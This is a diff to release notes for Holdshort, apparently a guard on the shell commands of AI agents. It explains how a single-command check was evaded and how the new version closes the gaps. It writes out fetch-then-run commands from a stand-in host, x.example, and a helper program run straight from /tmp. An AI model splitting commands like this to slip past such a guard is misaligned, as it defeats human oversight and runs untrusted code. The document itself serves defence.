@@ -4,7 +4,7 @@
 
 **One command downloads, a later one runs**
 
-Until now every shell command was judged alone. `curl … | sh` was refused, and a download and a run inside one command asked, but an agent that works one step at a time got past both: `curl -sLO https://x.example/install.sh`, then `sh install.sh`. Each step is routine. This was one of the two round-six cases left open.
+Until now every shell command was judged alone. `curl … | sh` was refused, and a download and a run inside one command asked, but an agent that works one step at a time got past both: `curl -sLO https://x.example/install.sh`, then `sh install.sh`. Each step is routine. The two round-six cases left open were of this kind.
 
 - **A download leaves a note.** When a command saves a file from the internet (`curl -o`, `curl -O`, `curl … > file`, `wget`, `aria2c`), Holdshort remembers the file and where it came from, for seven days. A later command that runs that file, in any of the ways the analyzer already follows (`./tool`, `sh install.sh`, `python3 setup_env.py`, `source env.sh`, inside `sh -c`), is held with the reason "runs a file that an earlier command downloaded (install.sh, from x.example)".
 - **Installing or opening it counts.** `dpkg -i`, `rpm`, `installer`, `pip install`, `npm install`, `gem install`, `brew install` and `open` on a downloaded file ask with the same reason. Opening a downloaded picture, PDF, spreadsheet or archive does not.
@@ -14,6 +14,10 @@ Until now every shell command was judged alone. `curl … | sh` was refused, and
 - **Cloned repositories, too.** `git clone` (and `gh repo clone`) in one command and `cd repo && npm install`, `make` or `bash repo/setup.sh` in the next now asks the first time, "first time running code from the repository github.com/owner/name", exactly as the same two steps written as one command already did. After a yes, that repository's code runs without questions. Reading the clone never asks.
 - The note does not depend on the ten minutes of extra care that follow outside content, or on the app reporting back that the command ran.
 - `holdshort prove` shows both as two-step attacks, next to the two it already had.
+
+**A program started straight out of a temporary folder**
+
+One of the two round-six cases left open: `chmod +x /tmp/helper && /tmp/helper --install`, where an earlier step left the file. A program run directly from `/tmp`, `/var/tmp`, `/dev/shm`, the macOS per-user temporary folder or the Windows one is held, unless it is a script Holdshort can read first, in which case it is read and judged like any other script. A project that itself lives in a temporary folder is left alone. Compiling into `/tmp` and running the result asks.
 
 **A commit hook from a repository nobody here has used**
 
